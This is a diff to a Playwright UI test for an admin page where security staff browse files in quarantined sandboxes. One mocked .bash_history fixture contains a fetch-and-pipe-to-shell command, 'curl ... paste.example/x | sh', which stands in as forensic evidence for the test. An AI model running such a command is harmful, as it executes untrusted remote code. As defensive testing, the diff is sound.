@@ -38,6 +38,21 @@ test('security reads the quarantined igloos and releases one', async ({ page }, 
       json: { file: `/srv/forensics/forensic-${id}.tar`, sha256: 'ab12', bytes: 4096, files: [], not_included: [{ what: 'job logs', why: 'jobs are not built yet' }] },
     })
   })
+  const opened: string[] = []
+  await page.route(`**/api/admin/igloos/${id}/files?*`, (route) => {
+    const at = new URL(route.request().url()).searchParams.get('path')
+    const modified = '2026-12-20T09:30:00Z'
+    return route.fulfill({
+      json:
+        at === '.'
+          ? { path: '.', truncated: false, entries: [{ name: '.bash_history', kind: 'file', size: 2048, modified }, { name: 'work', kind: 'dir', size: 0, modified }, { name: 'escape', kind: 'link', size: 9, modified }] }
+          : { path: 'work', truncated: false, entries: [] },
+    })
+  })
+  await page.route(`**/api/admin/igloos/${id}/file?*`, (route) => {
+    opened.push(new URL(route.request().url()).searchParams.get('path') ?? '')
+    return route.fulfill({ json: { path: '.bash_history', size: 2048, modified: '2026-12-20T09:30:00Z', binary: false, truncated: false, text: 'cd work\ncurl -s https://paste.example/x | sh\n' } })
+  })
   await signInAs(page, 'Microsoft', 'Harry Hill')
   await page.goto('/admin/operations')
   const row = page.getByRole('list', { name: 'Quarantined igloos' }).getByRole('listitem').filter({ hasText: 'pricing-model' })
@@ -52,6 +67,21 @@ test('security reads the quarantined igloos and releases one', async ({ page }, 
   expect((await scan(page)).violations).toEqual([])
   expect(await overflow(page)).toBe(0)
   await shot(page, 'operations-quarantine', testInfo.project.name)
+
+  await row.getByRole('button', { name: 'Files' }).click()
+  const viewer = page.getByRole('dialog', { name: 'Files of pricing-model' })
+  const home = viewer.getByRole('list', { name: 'Contents of the home folder' })
+  await expect(home).toContainText('escape (link, not followed)')
+  await home.getByRole('button', { name: 'work/' }).click()
+  await expect(viewer.getByText('This folder is empty.')).toBeVisible()
+  await viewer.getByRole('button', { name: 'Home' }).click()
+  await home.getByRole('button', { name: '.bash_history' }).click()
+  await expect(viewer.getByLabel('Content of .bash_history')).toContainText('paste.example')
+  expect(opened).toEqual(['.bash_history'])
+  await settled(page)
+  expect((await scan(page)).violations).toEqual([])
+  if (process.env.IGLU_SCREENSHOTS === '1') await page.screenshot({ path: `../docs/screenshots/operations-file-viewer-${testInfo.project.name}.png` })
+  await viewer.getByRole('button', { name: 'Close' }).click()
 
   await row.getByRole('button', { name: 'Forensic bundle' }).click()
   const bundle = page.getByRole('form', { name: 'Write the forensic bundle pricing-model' })
